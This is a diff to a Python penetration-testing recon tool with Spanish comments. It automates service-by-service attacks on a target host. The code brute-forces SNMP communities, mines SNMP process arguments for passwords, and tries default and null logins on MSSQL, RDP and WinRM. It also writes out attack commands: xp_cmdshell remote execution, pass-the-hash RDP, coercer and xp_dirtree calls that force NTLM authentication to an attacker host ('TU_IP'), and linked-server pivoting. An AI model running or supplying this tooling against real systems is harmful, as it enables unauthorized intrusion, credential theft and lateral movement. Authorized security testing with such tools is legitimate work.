+            res["missing"].append(f"wordlist de usuarios SMTP ({SMTP_USERLIST})")
+            res["next"].append(f"smtp-user-enum -M RCPT -m 10 -U <wordlist> -D {dom} -t {ip}   # no está {SMTP_USERLIST}: instala seclists")
 
     relay = False
     for lbl, txt in _nse_for(services, host, ("smtp",)):
@@ -8240,12 +8441,15 @@ def fp_smtp(ip, ports, services, host, deep, domains=(), extra_domain=None):
 
 def fp_imap_pop3(ip, ports, services, host, deep):
     res = _fp("imap_pop3", "IMAP / POP3", [p["port"] for p in ports])
+    clear_ports, stls_ports, caps_ports = [], set(), set()
     for p in ports:
         port = p["port"]
         banner = grab_banner(ip, port, timeout=5)
         _step(res, f"banner {ip}:{port}", bool(banner), banner or "(sin banner)")
         if port in (110, 143) and banner:
-            res["findings"].append(("info", f"{port}: correo en claro (sin TLS) — credenciales viajan sin cifrar"))
+            clear_ports.append(port)
+            if re.search(r"\b(STARTTLS|STLS)\b", banner):
+                stls_ports.add(port)
     _mail_cert_hosts, _mail_cert_emails = set(), set()
     _mail_caps = {"login_disabled": False, "starttls": False, "auth_plain": False,
                   "auth_login": False, "auth_cram_md5": False, "sasl": False}
@@ -8257,6 +8461,10 @@ def fp_imap_pop3(ip, ports, services, host, deep):
         if _lport is not None and _lport not in _mail_ports:
             continue                               # ssl-cert de 443/636/3389…: no es de este servicio de correo
         _step(res, f"nmap {lbl}", True, txt, note="lo que ya sacó nmap con sus scripts NSE para este servicio")
+        if "capabilities" in lbl.lower():
+            caps_ports.add(_lport)
+            if re.search(r"\b(STARTTLS|STLS)\b", txt):
+                stls_ports.add(_lport)
         # A#25 ssl-cert harvester: CN/SAN → hostname (vhost + /etc/hosts); emailAddress → identidad
         if "ssl-cert" in lbl.lower() or "subject" in txt.lower():
             _c = _parse_mail_ssl_cert(txt)
@@ -8268,6 +8476,12 @@ def fp_imap_pop3(ip, ports, services, host, deep):
             _caps = _parse_mail_capabilities(txt)
             for k, v in _caps.items():
                 _mail_caps[k] = _mail_caps.get(k) or v
+    for port in clear_ports:
+        if port in stls_ports:
+            res["findings"].append(("info", f"{port}: correo en claro, pero anuncia STARTTLS/STLS (cifra si el cliente lo pide)"))
+        else:
+            res["findings"].append(("info", f"{port}: correo en claro (sin TLS) — credenciales viajan sin cifrar"
+                                    + ("" if port in caps_ports else " (STARTTLS no comprobado)")))
     if _mail_cert_hosts:
         res["findings"].append(("info",
             f"Mail ssl-cert: hostnames descubiertos — {', '.join(sorted(_mail_cert_hosts)[:5])}"
@@ -8296,17 +8510,24 @@ def fp_imap_pop3(ip, ports, services, host, deep):
     # (110/995) el 'openssl s_client -connect ip:993' apuntaba a un puerto cerrado y no daba ningún
     # comando para el POP3 que sí estaba (#41). IMAP: 993(S)/143; POP3: 995(S)/110.
     _pts = {p["port"] for p in ports}
-    if 993 in _pts or 143 in _pts:
-        _ipt = 993 if 993 in _pts else 143
-        res["next"].append(f"openssl s_client -connect {ip}:{_ipt}   # IMAP{'S' if _ipt == 993 else ''}; luego: a LOGIN user pass / a LIST \"\" *")
-    if 995 in _pts or 110 in _pts:
-        _ppt = 995 if 995 in _pts else 110
-        res["next"].append(f"openssl s_client -connect {ip}:{_ppt}   # POP3{'S' if _ppt == 995 else ''}; luego: USER usuario / PASS contraseña / LIST / RETR 1")
+    # -quiet: sin él s_client toma como órdenes suyas las líneas que empiezan por R o Q («RETR 1»)
+    for tls_port, port, starttls, name, howto in (
+            (993, 143, "imap", "IMAP", 'a LOGIN user pass / a LIST "" *'),
+            (995, 110, "pop3", "POP3", "USER usuario / PASS contraseña / LIST / RETR 1")):
+        if tls_port in _pts:
+            res["next"].append(f"openssl s_client -crlf -quiet -connect {ip}:{tls_port}   # {name}S; luego: {howto}")
+        elif port in _pts and port in stls_ports:
+            res["next"].append(f"openssl s_client -starttls {starttls} -crlf -quiet -connect {ip}:{port}   # {name} con STARTTLS; luego: {howto}")
+        elif port in _pts:
+            res["next"].append(f"nc -C {ip} {port}   # {name} en claro; luego: {howto}")
     return res
 
 
 # OIDs de alto valor para enumerar cuando una community funciona.
+_SNMP_SYSTEM_OID = "1.3.6.1.2.1.1"
 _SNMP_OIDS = [
+    # el grupo system es lo único que enseña una vista limitada ('systemonly' de net-snmp)
+    (_SNMP_SYSTEM_OID, "grupo system (sysDescr, sysContact, sysName, sysLocation)"),
     ("1.3.6.1.2.1.25.4.2.1.2", "procesos en ejecución"),
     ("1.3.6.1.2.1.25.4.2.1.5", "parámetros de procesos (¡a veces credenciales en la línea de comando!)"),
     ("1.3.6.1.2.1.25.6.3.1.2", "software instalado"),
@@ -8320,6 +8541,12 @@ _SNMP_OIDS = [
 ]
 
 
+# Respuestas con '=' que NO son datos (snmpwalk hace un GET final cuando el subárbol está vacío)
+_SNMP_NODATA_RE = re.compile(r"= (?:No Such Object|No Such Instance|No more variables)")
+_SNMP_EXTEND_OUT_OID = "1.3.6.1.4.1.8072.1.3.2.3.1.2"
+_SNMP_SECRET_RE = re.compile(r"(?i)(pass|pwd|secret|credential|api[_-]?key|token)\w*[\"']?\s*[=:]|BEGIN [A-Z ]*PRIVATE KEY")
+
+
 # onesixtyone imprime una línea por community válida: "<ip> [community] sysDescr…"
 _ONESIXTYONE_RE = re.compile(r"^\S+\s+\[([^\]]*)\]", re.M)
 
@@ -8328,13 +8555,29 @@ def _snmp_walk_juicy(res, ip, comm, ver="-v2c"):
     """Walk dirigido a los OIDs jugosos con la community dada (procesos y sus argumentos
     —a veces con credenciales—, software, usuarios, puertos) y marca si aparecen secretos.
     `ver` es la versión de SNMP que respondió ('-v2c' o '-v1'): un agente solo-v1 (impresoras,
-    Cisco viejo) ignora en silencio las peticiones v2c, así que el walk tiene que usar la misma."""
+    Cisco viejo) ignora en silencio las peticiones v2c, así que el walk tiene que usar la misma.
+    Devuelve True si hay datos fuera del grupo system, False si el agente contestó que no los hay
+    (vista limitada) y None si algún recorrido quedó sin respuesta: no se sabe."""
+    got_data, silent = False, False
     for oid, desc in _SNMP_OIDS:
         # -On: OIDs NUMÉRICOS (man snmpcmd). Sin él net-snmp imprime 'iso.3.6…' o 'HOST-RESOURCES-MIB::…'
         # y _parse_snmp_loot (que busca '1.3.6.1.…') no casa nada.
         rc, o2 = run_capture(["snmpwalk", ver, "-On", "-c", comm, "-t", "3", "-r", "1", ip, oid], timeout=40)
-        vb = [l for l in o2.splitlines() if "=" in l]
-        _step(res, f"snmpwalk {ver} -On -c {comm} {ip} {oid}", bool(vb), o2, note=desc)
+        vb = [l for l in o2.splitlines() if "=" in l and not _SNMP_NODATA_RE.search(l)]
+        _step(res, f"snmpwalk {ver} -On -c {shlex.quote(comm)} {ip} {oid}", bool(vb), o2, note=desc)
+        if oid != _SNMP_SYSTEM_OID:
+            got_data = got_data or bool(vb)
+            silent = silent or not (vb or _SNMP_NODATA_RE.search(o2) or "End of MIB" in o2)
+        if oid == _SNMP_EXTEND_OUT_OID:
+            ext = [l for l in vb if l.lstrip(".").startswith(oid + ".")]
+            if ext:
+                secret = bool(_SNMP_SECRET_RE.search(o2))
+                shown = " | ".join(l.split("=", 1)[1].strip() for l in ext[:3])[:200]
+                if secret and not SHOW_SECRETS:
+                    shown = "***"
+                res["findings"].append(("alta" if secret else "info",
+                    f"SNMP: salida de comandos extend (community '{comm}')"
+                    + (" con posibles credenciales" if secret else "") + f": {shown}"))
         # '-p' solo cuenta si le sigue algo que parezca una clave: no una ruta (pidfile de snmpd), otra
         # opción (svchost '-p -s') ni un puerto. Un número que NO puede ser puerto sí es clave; con '-u'
         # al lado no basta para saberlo ('memcached -u memcache -p 11211')
@@ -8345,8 +8588,35 @@ def _snmp_walk_juicy(res, ip, comm, ver="-v2c"):
             res["findings"].append(("alta", _spc_f))
             _bulk = "snmpbulkwalk -v2c" if ver == "-v2c" else "snmpwalk -v1"   # GETBULK no existe en SNMPv1
             _attach_cmd(res, _spc_f, [
-                f"{_bulk} -c {comm} {ip} 1.3.6.1.2.1.25.4.2.1.5 | grep -iE 'pass|pwd|secret|/user:|/P:| -p +([^-/\" 0-9]|[0-9]+[^0-9\" ]|0[0-9]|[0-9]{{6}}|[7-9][0-9]{{4}})'"
+                f"{_bulk} -c {shlex.quote(comm)} {ip} 1.3.6.1.2.1.25.4.2.1.5 | grep -iE 'pass|pwd|secret|/user:|/P:| -p +([^-/\" 0-9]|[0-9]+[^0-9\" ]|0[0-9]|[0-9]{{6}}|[7-9][0-9]{{4}})'"
                 "   # lee los argumentos completos de los procesos: a veces traen user/pass en claro en la línea de comandos"])
+    return True if got_data else (None if silent else False)
+
+
+def _snmp_dump_cmd(ip, comm, ver):
+    bulk = "snmpbulkwalk -v2c" if ver == "-v2c" else "snmpwalk -v1"      # GETBULK no existe en v1
+    return (f"{bulk} -c {shlex.quote(comm)} {ip} | tee snmp.txt ; grep -iE 'pass|user|cred|key|extend|@' snmp.txt"
+            "   # volcar todo y buscar secretos")
+
+
+def _snmp_version(res, ip, comm):
+    """Versión con la que responde `comm`: onesixtyone pregunta en SNMPv1, así que la community que
+    encuentra puede no servir en v2c."""
+    for ver in ("-v2c", "-v1"):
+        cmd = ["snmpwalk", ver, "-c", comm, "-t", "3", "-r", "1", ip, "1.3.6.1.2.1.1.1.0"]
+        _rc, out = run_capture(cmd, timeout=20)
+        if _snmp_ok(out):
+            _step(res, shlex.join(cmd), True, out, note=f"versión con la que responde '{comm}'")
+            return ver
+    return "-v2c"
+
+
+def _snmp_brute(res, ip):
+    """Communities válidas según onesixtyone con la wordlist (requiere binario y fichero)."""
+    rc, out = run_capture(["onesixtyone", "-c", SNMP_WORDLIST, ip], timeout=90)
+    _step(res, f"onesixtyone -c {SNMP_WORDLIST} {ip}", rc == 0, out,
+          note="fuerza bruta de community con la wordlist (manda toda por UDP a la vez)")
+    return [c for c in dict.fromkeys(_ONESIXTYONE_RE.findall(out)) if c]
 
 
 def _snmp_find_community(res, ip, deep=True):
@@ -8378,16 +8648,16 @@ def _snmp_find_community(res, ip, deep=True):
     if not Path(SNMP_WORDLIST).is_file():
         res["next"].append(f"onesixtyone -c <wordlist> {ip}   # instala seclists o pasa --snmp-wordlist FICHERO")
         return None, "-v2c"
-    rc, out = run_capture(["onesixtyone", "-c", SNMP_WORDLIST, ip], timeout=90)
-    _step(res, f"onesixtyone -c {SNMP_WORDLIST} {ip}", rc == 0, out,
-          note="'public' no respondió → fuerza bruta de community con la wordlist (manda toda por UDP a la vez)")
-    comms = [c for c in dict.fromkeys(_ONESIXTYONE_RE.findall(out)) if c]
+    comms = _snmp_brute(res, ip)                    # 'public' no respondió
+    res["_snmp_comms"] = comms
+    if not comms:
+        return None, "-v2c"
+    ver = _snmp_version(res, ip, comms[0])
     if len(comms) > 1:
         _comms_f = f"SNMP: varias communities válidas por fuerza bruta: {', '.join(comms)}"
         res["findings"].append(("alta", _comms_f))
-        _attach_cmd(res, _comms_f, [
-            f"snmpbulkwalk -v2c -c {comms[0]} {ip} | tee snmp.txt ; grep -iE 'pass|user|cred|key|extend|@' snmp.txt   # vuelca el árbol con la community buena y busca secretos"])
-    return (comms[0] if comms else None), "-v2c"   # onesixtyone usa v2c → el árbol se vuelca por v2c
+        _attach_cmd(res, _comms_f, [_snmp_dump_cmd(ip, comms[0], ver)])
+    return comms[0], ver
 
 
 def fp_snmp(ip, ports, services, host, deep):
@@ -8397,12 +8667,37 @@ def fp_snmp(ip, ports, services, host, deep):
         res["next"].append(f"onesixtyone -c {SNMP_WORDLIST} {ip} ; snmpbulkwalk -v2c -c COMMUNITY {ip}")
         return res
     comm, snmp_ver = _snmp_find_community(res, ip, deep)   # ('public'/community/None, '-v2c'|'-v1')
+    found = res.pop("_snmp_comms", None)        # None: no se ha lanzado onesixtyone
     if comm:
         _vtag = " (solo SNMPv1)" if snmp_ver == "-v1" else ""
+        _idx = len(res["findings"])
         res["findings"].append(("alta", f"SNMP: community de lectura válida — '{comm}'{_vtag} (el árbol SNMP es accesible)"))
-        _snmp_walk_juicy(res, ip, comm, snmp_ver)    # con la community buena → walk a los OIDs jugosos (misma versión)
-        _bulkcmd = "snmpbulkwalk -v2c" if snmp_ver == "-v2c" else "snmpwalk -v1"   # GETBULK no existe en v1
-        res["next"].append(f"{_bulkcmd} -c {comm} {ip} | tee snmp.txt ; grep -iE 'pass|user|cred|key|extend|@' snmp.txt   # volcar todo y buscar secretos")
+        # con la community buena → walk a los OIDs jugosos (misma versión)
+        seen_data = _snmp_walk_juicy(res, ip, comm, snmp_ver)
+        listed = found or []                    # las que ya cita «varias communities»
+        if seen_data is None:
+            _add_gap(res, f"SNMP: con la community '{comm}' el agente dejó de responder al recorrer el árbol: "
+                          "procesos, software y usuarios sin comprobar.")
+        if seen_data is False:
+            res["findings"][_idx] = ("alta", f"SNMP: community de lectura válida — '{comm}'{_vtag}, pero con vista "
+                                             "limitada (solo el grupo system o nada): otra community puede ver más")
+            if found is None:
+                if deep and have("onesixtyone") and Path(SNMP_WORDLIST).is_file():
+                    found = _snmp_brute(res, ip)
+                else:
+                    res["next"].append(f"onesixtyone -c {SNMP_WORDLIST} {ip}   # busca una community con vista completa")
+        for other in [c for c in (found or []) if c != comm][:4]:
+            _ov = _snmp_version(res, ip, other)
+            _dump = _snmp_dump_cmd(ip, other, _ov)
+            res["next"].append(_dump)
+            if other not in listed:
+                _other_f = f"SNMP: otra community de lectura válida — '{other}'"
+                res["findings"].append(("alta", _other_f))
+                _attach_cmd(res, _other_f, [_dump])
+            _snmp_walk_juicy(res, ip, other, _ov)
+        _dump = _snmp_dump_cmd(ip, comm, snmp_ver)
+        if _dump not in res["next"]:            # ya sale con «varias communities»
+            res["next"].append(_dump)
         # A#3 SNMP loot: parse de los OIDs jugosos que _snmp_walk_juicy capturó en res["steps"]
         _snmp_combined = "\n".join(s.get("output", "") for s in res["steps"]
                                    if "snmpwalk" in s.get("cmd", ""))
@@ -8446,7 +8741,8 @@ def fp_redis(ip, ports, services, host, deep):
         for p in ports:
             port = p["port"]
             rc, out = run_capture(["redis-cli", "-h", ip, "-p", str(port), "INFO", "server"], timeout=20)
-            _step(res, f"redis-cli -h {ip} -p {port} INFO server", rc == 0, out, note="acceso sin autenticar")
+            _step(res, f"redis-cli -h {ip} -p {port} INFO server", rc == 0 and "DENIED" not in (out or ""), out,
+                  note="acceso sin autenticar")
             if out and "redis_version" in out:
                 res["findings"].append(("critica", f"Redis {port}: accesible SIN autenticación (INFO respondió)"))
                 # #22: la versión ya viene en el INFO — exponerla para cruzarla con CVEs conocidas
@@ -8463,6 +8759,9 @@ def fp_redis(ip, ports, services, host, deep):
                 ]
             elif "NOAUTH" in out:
                 res["findings"].append(("info", f"Redis {port}: requiere contraseña (NOAUTH)"))
+            elif "DENIED" in out:
+                res["findings"].append(("info", f"Redis {port}: modo protegido (DENIED) — solo acepta conexiones "
+                                        "locales: útil desde un pivot o SSRF"))
     else:
         res["missing"].append("redis-cli (redis-tools)")
     for lbl, txt in _nse_for(services, host, ("redis",)):
@@ -8481,10 +8780,11 @@ def fp_generic(proto, title, ip, ports, services, host, nse_ids, nexts):
 
 
 def fp_oracle(ip, ports, services, host, deep):
+    _op = _pick_port(ports, 1521)
     res = fp_generic("oracle", "Oracle TNS", ip, ports, services, host, ("oracle",), [
-        f"sudo nmap -p1521 -sV {ip} --open --script oracle-sid-brute   # descubrir el SID",
-        f"odat all -s {ip}   # (odat) barrido completo una vez tengas SID/creds",
-        f"sqlplus scott/tiger@{ip}/XE   # probar credenciales por defecto",
+        f"sudo nmap -p{_op} -sV {ip} --open --script oracle-sid-brute   # descubrir el SID",
+        f"odat all -s {ip}" + (f" -p {_op}" if _op != 1521 else "") + "   # (odat) barrido completo una vez tengas SID/creds",
+        f"sqlplus scott/tiger@{ip}" + (f":{_op}" if _op != 1521 else "") + "/XE   # probar credenciales por defecto",
     ])
     if have("tnscmd10g"):
         _tp = ports[0]["port"] if ports else 1521
@@ -8535,6 +8835,9 @@ def fp_tftp(ip, ports, services, host, deep):
             res["next"].append(_c)
             _tftp_cmds.append(_c)
         _attach_cmd(res, _tftp_f, _tftp_cmds[:3])
+    elif rc != 0:
+        _add_gap(res, "TFTP: nombres de fichero sin comprobar (nmap falló o agotó el tiempo; -sU necesita root).")
+        res["next"].append("sudo " + shlex.join(cmd) + "   # repite tftp-enum: aquí no terminó")
     else:
         res["next"].append(
             f"tftp {ip} -c get <fichero>   # tftp-enum no encontró nada por nombre común; sin un nombre conocido hay poco más que leer a ciegas")
@@ -8735,7 +9038,10 @@ def fp_winrm(ip, ports, services, host, deep):
     res["findings"].append(("info", f"WinRM expuesto ({pstr}) — con credenciales válidas da shell (evil-winrm)"))
     nxc = nxc_bin()
     if nxc:
-        nxc_auth(nxc, "winrm", ip, res)                # fallback null → guest → Administrator
+        # nxc winrm ya prueba 5985 y 5986: --port solo si no está ninguno de los dos
+        _wnp = [p["port"] for p in ports]
+        nxc_auth(nxc, "winrm", ip, res,                # fallback null → guest → Administrator
+                 port=None if (not _wnp or {5985, 5986} & set(_wnp)) else _wnp[0])
     else:
         res["missing"].append("nxc/netexec")
     # Interpola el puerto: 5986 es WinRM sobre HTTPS y evil-winrm necesita '-S' (si no, falla contra
@@ -8767,7 +9073,9 @@ def fp_ssh(ip, ports, services, host, deep):
     for _asev, _atxt in _ssh_algo:
         res["findings"].append((_asev, _atxt))
     if _ssh_algo:
-        res["next"].append(f"ssh-audit {ip}   # auditoría completa de algoritmos SSH (confirma Terrapin/CBC/MACs/KEX débiles)")
+        _ap = ports[0]["port"] if ports else 22
+        res["next"].append("ssh-audit " + (f"-p {_ap} " if _ap != 22 else "")
+                           + f"{ip}   # auditoría completa de algoritmos SSH (confirma Terrapin/CBC/MACs/KEX débiles)")
     # A#4: cruza el banner SSH (OpenSSH_x.y) con _VERSION_CVES (p. ej. CVE-2018-15473 userenum).
     for p in ports:
         _ssh_banner = ((p.get("banner") or " ".join(x for x in (p.get("product"), p.get("version")) if x))
@@ -8833,16 +9141,18 @@ def fp_rdp(ip, ports, services, host, deep):
         "por RDP (puede bloquear cuentas); y los scripts nmap 'rdp-*' dejan la cookie mstshash=nmap "
         "que un EDR detecta."))
     nxc = nxc_bin()
+    _rport = _pick_port(ports, 3389)
+    _rv = f"{ip}:{_rport}" if _rport != 3389 else ip
     if nxc:
-        nxc_auth(nxc, "rdp", ip, res)                  # fallback null → guest → Administrator
+        nxc_auth(nxc, "rdp", ip, res, port=_rport)     # fallback null → guest → Administrator
     else:
         res["missing"].append("nxc/netexec")
     for lbl, txt in _nse_for(services, host, ("rdp",)):
         _step(res, f"nmap {lbl}", True, txt,
               note="NLA/cifrado y datos NTLM (hostname, dominio, versión) que ya sacó nmap")
     res["next"] += [
-        f"{_rdp_bin()} /v:{ip} /u:USER /p:PASS +clipboard /cert:ignore   # conectar con credenciales",
-        f"{_rdp_bin()} /v:{ip} /u:USER /pth:HASH +clipboard /cert:ignore   # conectar con hash NTLM (pass-the-hash)",
+        f"{_rdp_bin()} /v:{_rv} /u:USER /p:PASS +clipboard /cert:ignore   # conectar con credenciales",
+        f"{_rdp_bin()} /v:{_rv} /u:USER /pth:HASH +clipboard /cert:ignore   # conectar con hash NTLM (pass-the-hash)",
     ]
     return res
 
@@ -8866,7 +9176,7 @@ def fp_vnc(ip, ports, services, host, deep):
                 res["findings"].append(("critica", f"VNC {p['port']}: posible acceso remoto gráfico SIN autenticación"))
     else:
         res["missing"].append("nxc/netexec")
-    res["next"].append(f"vncviewer {ip}::PUERTO   # conectar (prueba cada puerto VNC abierto)")
+    res["next"] += [f"vncviewer {ip}::{p['port']}   # conectar" for p in ports]
     return res
 
 
@@ -8917,8 +9227,11 @@ def fp_msrpc(ip, ports, services, host, deep):
     rpcdump_confirmed = False   # rpcdump SÍ corrió y dio un resultado usable (negativo incluido)
     if rpcdump:
         rc, out = run_capture([rpcdump, ip], timeout=40)
-        rpcdump_confirmed = rc == 0
-        _step(res, f"{rpcdump} {ip}", rc == 0, _condense_rpcdump(out),
+        # rpcdump.py sale con 0 aunque no conecte ('Protocol failed'): solo vale si trae endpoints
+        rpcdump_confirmed = rc == 0 and bool(re.search(r"Received (?:\d+|one) endpoints?\.|Protocol: ", out or ""))
+        if not rpcdump_confirmed:
+            _add_gap(res, "MSRPC: rpcdump no obtuvo endpoints: spooler/MS-EFSR (coacción) sin comprobar.")
+        _step(res, f"{rpcdump} {ip}", rpcdump_confirmed, _condense_rpcdump(out),
               note="lista los endpoints RPC expuestos: destapa servicios internos (spooler, eventlog, task scheduler…). Se omiten los cientos de bindings ncalrpc LOCALES (ruido, no accesibles por red)")
         if _SPOOLER_RPC_RX.search(out or ""):
             spooler = True
@@ -8992,8 +9305,9 @@ def fp_msrpc(ip, ports, services, host, deep):
     # los cubre. Coacción AUTENTICADA (hace falta una cuenta de dominio). Solo en DCs. (#falso neg real)
     if not coerce and is_domain_controller(services):
         res["next"].append(
-            f"coercer coerce -u USER -p PASS -d DOMINIO --target-ip {ip} --listener-ip TU_IP   # rpcdump no vio "
-            "spooler/MS-EFSR, pero en un DC DFSCoerce (MS-DFSNM, servicio DFS casi siempre activo) y ShadowCoerce "
+            f"coercer coerce -u USER -p PASS -d DOMINIO --target-ip {ip} --listener-ip TU_IP   # "
+            + ("rpcdump no vio spooler/MS-EFSR, pero " if rpcdump_confirmed else "spooler/MS-EFSR sin comprobar; ")
+            + "en un DC DFSCoerce (MS-DFSNM, servicio DFS casi siempre activo) y ShadowCoerce "
             "(MS-FSRVP, si está habilitado) suelen coaccionar NTLM aunque PetitPotam esté parcheado — coercer "
             f"prueba ambos (alternativa: python3 dfscoerce.py -u USER -p PASS -d DOMINIO TU_IP {ip}). Combina con "
             "relay a LDAPS/CA (paso MANUAL/activo)")
@@ -9012,33 +9326,31 @@ def fp_mssql(ip, ports, services, host, deep):
     un intento por cuenta — no es fuerza bruta."""
     res = _fp("mssql", "MSSQL", [p["port"] for p in ports])
     nxc = nxc_bin()
-    # instancia en puerto dinámico (sin 1433): sin --port, nxc y mssqlclient van a uno cerrado
-    _pn = {p["port"] for p in ports}
-    mport = None if not _pn or 1433 in _pn else min(_pn)
-    pargs = ["--port", str(mport)] if mport else []
-    pa = f" --port {mport}" if mport else ""
-    ipa = f" -port {mport}" if mport else ""      # impacket-mssqlclient
     if nxc:
         _mssql_auth_ok = False
-        _mssql_auth_user = None
+        _mssql_auth_user = ""
+        _msport = _pick_port(ports, 1433)     # instancia con nombre: no siempre es el 1433
+        _pp = ["--port", str(_msport)] if _msport != 1433 else []
+        _ppt = "".join(" " + x for x in _pp)
         for user, lbl in (("sa", "'sa' sin contraseña"), ("", "sesión nula (Windows auth)")):
             # 'sa' es una cuenta SQL local: sin --local-auth nxc la autentica como DOMINIO\sa (Windows auth)
             _la = ["--local-auth"] if user == "sa" else []
-            rc, out = run_capture([nxc, "mssql", ip, "-u", user, "-p", ""] + pargs + _la, timeout=40)
+            rc, out = run_capture([nxc, "mssql", ip, "-u", user, "-p", ""] + _la + _pp, timeout=40)
             ok = _nxc_ok(out)
-            _step(res, f"{nxc} mssql {ip}{pa} -u '{user}' -p ''" + "".join(" " + x for x in _la), ok, out,
+            _step(res, f"{nxc} mssql {ip} -u '{user}' -p ''" + "".join(" " + x for x in _la + _pp), ok, out,
                   note=f"probar {lbl} (MSSQL a menudo trae 'sa' sin contraseña → xp_cmdshell → RCE)")
             if re.search(r"\(Pwn3d!\)", out) or ok:
                 _mssql_login_f = f"MSSQL: login como {lbl} (posible RCE vía xp_cmdshell)"
                 res["findings"].append(("critica", _mssql_login_f))
-                _lat = " --local-auth" if user == "sa" else ""
-                _mssql_x = f"nxc mssql {ip}{pa} -u {user or 'USER'} -p ''{_lat} -x 'whoami'   # si hay exec habilitado, RCE"
+                _lat = "".join(" " + x for x in _la)
+                _mssql_x = f"nxc mssql {ip}{_ppt} -u {shlex.quote(user)} -p ''{_lat} -x 'whoami'   # si hay exec habilitado, RCE"
+                _imp = _mssqlclient_cmd(ip, user, "", port=_msport, windows_auth=user != "sa")
                 res["next"].append(_mssql_x)
                 _attach_cmd(res, _mssql_login_f, [
                     _mssql_x,
-                    f"impacket-mssqlclient {user or 'sa'}:''@{ip}{ipa}   # -> enable_xp_cmdshell; luego xp_cmdshell 'whoami' (RCE como la cuenta de servicio SQL)"])
-                res["next"].append(f"impacket-mssqlclient {user or 'sa'}:''@{ip}{ipa}  ->  EXEC master..xp_dirtree '\\\\TU_IP\\share', 1, 1   # fuerza auth NTLM saliente hacia ti (coerción, misma familia que PrinterBug) — captúrala con responder/ntlmrelayx")
-                res["next"].append(f"impacket-mssqlclient {user or 'sa'}:''@{ip}{ipa}  ->  EXEC sp_linkedservers; luego EXECUTE('SELECT 1') AT [servidor_enlazado]   # pivota a otra instancia SQL si hay linked servers configurados")
+                    f"{_imp}   # -> enable_xp_cmdshell; luego xp_cmdshell 'whoami' (RCE como la cuenta de servicio SQL)"])
+                res["next"].append(f"{_imp}  ->  EXEC master..xp_dirtree '\\\\TU_IP\\share', 1, 1   # fuerza auth NTLM saliente hacia ti (coerción, misma familia que PrinterBug) — captúrala con responder/ntlmrelayx")
+                res["next"].append(f"{_imp}  ->  EXEC sp_linkedservers; luego EXECUTE('SELECT 1') AT [servidor_enlazado]   # pivota a otra instancia SQL si hay linked servers configurados")
                 _mssql_auth_ok = True
                 _mssql_auth_user = user
                 break
@@ -9047,10 +9359,12 @@ def fp_mssql(ip, ports, services, host, deep):
         # checkea Channel Binding. nxc no tiene '-M mssql_dumper' como safe por defecto (busca
         # texto en TODAS las tablas; útil pero puede ser ruidoso — queda como paso MANUAL).
         if _mssql_auth_ok:
-            _m_auth = _mssql_auth_user or "sa"
+            _m_auth = _mssql_auth_user            # '' = entró la sesión nula
             _mssql_mods = ("enum_logins", "enum_links", "enum_impersonate", "mssql_cbt")
-            rc, _mout, _ = _run_nxc_mods(res, [nxc, "mssql", ip, "-u", _m_auth, "-p", ""] + pargs + (["--local-auth"] if _m_auth == "sa" else []), _mssql_mods, 120)
-            _mshown = f"{nxc} mssql {ip}{pa} -u {shlex.quote(_m_auth)} -p '' " + " ".join(f"-M {m}" for m in _mssql_mods)
+            _mla = ["--local-auth"] if _m_auth == "sa" else []
+            _mlat = "".join(" " + x for x in _mla)
+            rc, _mout, _ = _run_nxc_mods(res, [nxc, "mssql", ip, "-u", _m_auth, "-p", ""] + _mla + _pp, _mssql_mods, 120)
+            _mshown = f"{nxc} mssql {ip}{_ppt} -u {shlex.quote(_m_auth)} -p ''{_mlat} " + " ".join(f"-M {m}" for m in _mssql_mods)
             _mper = _nxc_split_by_module(_mout or "", _mssql_mods)
             _mhit = False
             _step(res, _mshown, False, _mout or "",
@@ -9072,7 +9386,7 @@ def fp_mssql(ip, ports, services, host, deep):
                            "sp_linkedservers lista también la propia instancia: descártala)")
                 res["findings"].append(("alta", _ml_txt))
                 _attach_cmd(res, _ml_txt, [
-                    f"impacket-mssqlclient {_m_auth}:''@{ip}{ipa}   # luego: EXECUTE('xp_cmdshell ''whoami''') AT [{links[0]}]   # paso MANUAL (si el linked corre sysadmin)"])
+                    _mssqlclient_cmd(ip, _m_auth, "", port=_msport, windows_auth=_m_auth != "sa") + f"   # luego: EXECUTE('xp_cmdshell ''whoami''') AT [{links[0]}]   # paso MANUAL (si el linked corre sysadmin)"])
             imps = _parse_enum_impersonate(_mper["enum_impersonate"])
             if imps:
                 _mhit = True
@@ -9084,7 +9398,7 @@ def fp_mssql(ip, ports, services, host, deep):
                            "Se confirma con nxc -M mssql_priv (ACTION=enum_priv) o a mano")
                 res["findings"].append(("alta", _mi_txt))
                 _attach_cmd(res, _mi_txt, [
-                    f"nxc mssql {ip}{pa} -u {shlex.quote(_m_auth)} -p '' -M mssql_priv -o ACTION=enum_priv   # paso MANUAL: enum_priv (la acción por defecto) solo ENUMERA la ruta de impersonación/db_owner hasta sysadmin; ACTION=privesc SÍ intenta convertirte en sysadmin — NUNCA se encadena solo"])
+                    f"nxc mssql {ip}{_ppt} -u {shlex.quote(_m_auth)} -p ''{_mlat} -M mssql_priv -o ACTION=enum_priv   # paso MANUAL: enum_priv (la acción por defecto) solo ENUMERA la ruta de impersonación/db_owner hasta sysadmin; ACTION=privesc SÍ intenta convertirte en sysadmin — NUNCA se encadena solo"])
             # Channel Binding: si NO está activo, los logins NTLM son relayables
             # (mssql_cbt solo existe en la rama de desarrollo de nxc; ver _parse_mssql_cbt)
             if _parse_mssql_cbt(_mper["mssql_cbt"]) is True:
@@ -9096,10 +9410,11 @@ def fp_mssql(ip, ports, services, host, deep):
         res["missing"].append("nxc/netexec")
     for lbl, txt in _nse_for(services, host, ("ms-sql",)):
         _step(res, f"nmap {lbl}", True, txt, note="instancia, versión y NTLM-info de MSSQL que ya sacó nmap")
+    _mpt = f" -port {_pick_port(ports, 1433)}" if _pick_port(ports, 1433) != 1433 else ""
     if looks_domain_joined(services, host):
-        res["next"].append(f"impacket-mssqlclient USER:'PASS'@{ip}{ipa} -windows-auth   # Windows auth con credenciales de DOMINIO (USER:PASS se rellena con la credencial válida si palantir encuentra una)")
+        res["next"].append(f"impacket-mssqlclient USER:'PASS'@{ip} -windows-auth{_mpt}   # Windows auth con credenciales de DOMINIO (USER:PASS se rellena con la credencial válida si palantir encuentra una)")
     else:
-        res["next"].append(f"impacket-mssqlclient USER:'PASS'@{ip}{ipa}   # SQL auth con una credencial (USER:PASS se rellena con la válida si la hay; si es 'sa' u otra cuenta SQL local NO añadas -windows-auth, con una de dominio sí)")
+        res["next"].append(f"impacket-mssqlclient USER:'PASS'@{ip}{_mpt}   # SQL auth con una credencial (USER:PASS se rellena con la válida si la hay; si es 'sa' u otra cuenta SQL local NO añadas -windows-auth, con una de dominio sí)")
     return res
 
 
